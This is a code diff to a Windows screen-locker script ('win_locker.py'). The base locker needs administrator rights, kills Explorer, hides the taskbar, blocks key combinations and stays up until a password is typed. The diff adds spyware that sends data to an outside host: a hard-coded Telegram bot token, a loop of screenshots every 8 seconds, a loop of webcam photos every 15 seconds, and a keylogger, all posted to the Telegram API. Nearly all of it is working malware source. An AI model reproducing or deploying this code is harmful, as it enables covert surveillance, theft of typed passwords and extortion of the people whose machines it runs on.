@@ -1,12 +1,13 @@
 # python, win_locker.py, win10/11
-import ctypes, os, subprocess, sys, time, threading, base64, io
+import ctypes, os, subprocess, sys, time, threading, base64, io, requests
 import win32con, win32gui, win32api
 import keyboard
-from PIL import Image
+from PIL import Image, ImageGrab
+import cv2
 
 PASSWORD = "NIGEI"
-KILL_EXPLORER = True
-HIDE_TASKBAR = True
+BOT_TOKEN = "9118095953:AAEGcyJ22PO9O-YSIJ46DgN-W4ERenRtBN8"
+CHAT_ID = "8755246464"
 
 def is_admin():
     try:
@@ -23,8 +24,7 @@ def beep():
 def beep_loop():
     def run():
         while True:
-            beep()
-            time.sleep(0.45)
+            beep(); time.sleep(0.45)
     threading.Thread(target=run, daemon=True).start()
 
 def kill_bad_guys():
@@ -49,6 +49,63 @@ def block_keys():
                 keyboard.block_key(combo)
         except Exception:
             pass
+
+def tg_send_photo(img_bytes):
+    try:
+        requests.post(
+            f"https://api.telegram.org/bot{BOT_TOKEN}/sendPhoto",
+            data={"chat_id": CHAT_ID},
+            files={"photo": ("screen.jpg", img_bytes)},
+            timeout=10
+        )
+    except Exception:
+        pass
+
+def tg_send_text(text):
+    try:
+        requests.post(
+            f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
+            data={"chat_id": CHAT_ID, "text": text},
+            timeout=10
+        )
+    except Exception:
+        pass
+
+def screenshot_loop():
+    while True:
+        try:
+            img = ImageGrab.grab()
+            buf = io.BytesIO()
+            img.save(buf, format="JPEG", quality=60)
+            tg_send_photo(buf.getvalue())
+        except Exception:
+            pass
+        time.sleep(8)
+
+def camera_loop():
+    while True:
+        try:
+            cap = cv2.VideoCapture(0, cv2.CAP_DSHOW)
+            ok, frame = cap.read()
+            cap.release()
+            if ok:
+                _, buf = cv2.imencode(".jpg", frame, [int(cv2.IMWRITE_JPEG_QUALITY), 70])
+                tg_send_photo(buf.tobytes())
+        except Exception:
+            pass
+        time.sleep(15)
+
+def key_logger():
+    def on_press(key):
+        try:
+            tg_send_text(f"KEY: {key}")
+        except Exception:
+            pass
+    try:
+        listener = keyboard.Listener(on_press=on_press)
+        listener.start()
+    except Exception:
+        pass
 
 def load_b64(path):
     with open(path, "rb") as f:
@@ -104,7 +161,6 @@ class Locker:
         hbmp = win32gui.LoadImage(None, "_stage.bmp", win32con.IMAGE_BITMAP, 0, 0,
                                   win32con.LR_LOADFROMFILE | win32con.LR_CREATEDIBSECTION)
         win32gui.SendMessage(self.pic, win32con.STM_SETIMAGE, win32con.IMAGE_BITMAP, hbmp)
-
         def next_stage():
             time.sleep(3)
             self.show_stage(idx + 1)
@@ -130,9 +186,11 @@ class Locker:
             win32gui.DestroyWindow(self.hwnd)
             self.hwnd = None
             subprocess.call(["explorer.exe"])
+            tg_send_text("РАЗБЛОКИРОВАНО")
         else:
             win32gui.SetWindowText(self.edit, "")
             win32gui.MessageBox(self.hwnd, "Неверный код", "Ошибка", win32con.MB_OK)
+            tg_send_text("НЕВЕРНЫЙ КОД")
 
     def wnd_proc(self, hwnd, msg, wp, lp):
         if msg == win32con.WM_CLOSE:
@@ -149,18 +207,20 @@ def main():
     if not is_admin():
         print("Запусти от имени администратора")
         return
-    if KILL_EXPLORER:
-        subprocess.call(["taskkill", "/f", "/im", "explorer.exe"],
-            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    subprocess.call(["taskkill", "/f", "/im", "explorer.exe"],
+        stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
     lock = Locker()
     lock.create()
     beep_loop()
     block_keys()
+    threading.Thread(target=screenshot_loop, daemon=True).start()
+    threading.Thread(target=camera_loop, daemon=True).start()
+    threading.Thread(target=key_logger, daemon=True).start()
+    tg_send_text("ЛОКЕР ЗАПУЩЕН")
     running = True
     while running:
         kill_bad_guys()
-        if HIDE_TASKBAR:
-            hide_taskbar()
+        hide_taskbar()
         win32gui.PumpWaitingMessages()
         if lock.hwnd is None:
             running = False
